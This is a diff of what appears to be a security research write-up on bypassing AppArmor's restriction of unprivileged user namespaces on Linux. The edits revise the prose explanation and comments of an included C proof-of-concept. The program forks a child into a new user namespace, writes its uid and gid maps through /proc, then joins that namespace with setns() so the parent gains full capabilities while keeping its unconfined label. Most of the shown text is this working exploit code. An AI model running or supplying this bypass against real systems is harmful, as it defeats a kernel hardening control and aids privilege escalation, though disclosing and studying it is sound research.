@@ -221,11 +221,11 @@ I happened to find a more general bypass. As we saw in `apparmor_userns_create`,
 To circumvent this we can just:
 - fork and create an unpriv userns
 - overwite `setgroups`, `uid_map` and `gid_map` of the child process through /proc/
-- open child's unpriv userns `/proc/childpid/ns/user`
-- setns(nsfd, CLONE_NEWUSER) in the parent
+- open child's unpriv userns `/proc/<childpid>/ns/user`
+- `setns(nsfd, CLONE_NEWUSER)` in the parent
 - WIN
 
-When we call `setns()` on the opened user namespace fd, `userns_install()` is called. Unlike `create_user_ns()`, this path does not invoke the userns_create LSM hook (`apparmor_userns_create()`), so the transition to unprivileged_userns never happens and our original AppArmor label (unconfined) is preserved.
+When we call `setns()` on the opened user namespace fd, `userns_install()` is called. Unlike `create_user_ns()`, this path does not invoke the `userns_create` LSM hook (`apparmor_userns_create()`), so the transition to unprivileged_userns never happens and our original AppArmor label (unconfined) is preserved.
 
 ```c
 static int userns_install(struct nsset *nsset, struct ns_common *ns)
@@ -276,7 +276,7 @@ static int userns_install(struct nsset *nsset, struct ns_common *ns)
 }
 ```
 
-And because we are allowed to overwrite the child's capabilities when he is sitting in a userns, joining the target userns calls `set_cred_user_ns()`, which gives us full capabilities in the target userns while preserving our original AppArmor label (unconfined).
+Calling `set_cred_user_ns()` gives us full capabilities in the target userns while preserving our original AppArmor label (unconfined).
 
 We get the credentials of the target ns without the restrictions applied on its profile!
 
@@ -369,8 +369,6 @@ int main(int argc, char **argv) {
 
   if (pid == 0) {
     close(syncfd[0]);
-    // Kernel assigns userns_new to this child and AppArmor labels only THIS
-    // child's new cred "unprivileged_userns". Our parent keeps its label.
     if (unshare(CLONE_NEWUSER) != 0) { perror("child unshare"); _exit(12); }
     if (write(syncfd[1], "r", 1) != 1) _exit(13);
     for (;;) pause();
@@ -382,8 +380,7 @@ int main(int argc, char **argv) {
   close(syncfd[0]);
 
   // Parent is ns->owner (euid == ns->owner in init_user_ns), which cap_capable()
-  // treats as having all caps over the child userns. Because parent still holds
-  // its non-restricted label, AppArmor's capability hook allows these writes.
+  // treats as having all caps over the child userns.
   char p[256], map[64];
   snprintf(p, sizeof p, "/proc/%d/setgroups", pid);
   wrfile(p, "deny\n");
@@ -394,7 +391,7 @@ int main(int argc, char **argv) {
   snprintf(map, sizeof map, "0 %u 1\n", g);
   wrfile(p, map);
 
-  // Open child userns handle before reaping child; nsfs fd keeps ns alive.
+  // Open child's ns
   snprintf(p, sizeof p, "/proc/%d/ns/user", pid);
   int nsfd = open(p, O_RDONLY | O_CLOEXEC);
   if (nsfd < 0) { perror("open ns"); kill(pid, SIGKILL); return 15; }
@@ -402,12 +399,11 @@ int main(int argc, char **argv) {
   waitpid(pid, NULL, 0);
 
   // setns(userns) calls userns_install() -> set_cred_user_ns(), which sets full
-  // caps for the namespace but never invokes userns_create LSM hook and never
-  // changes our AppArmor label. We enter with our original clean label.
+  // caps for the namespace but never invokes userns_create
   if (setns(nsfd, CLONE_NEWUSER) != 0) { perror("setns"); return 16; }
   close(nsfd);
 
-  execvp(argv[1], &argv[1]);
+  execvp(argv[1], &argv[1]); // priv userns
   perror("execvp");
   return 127;
 }
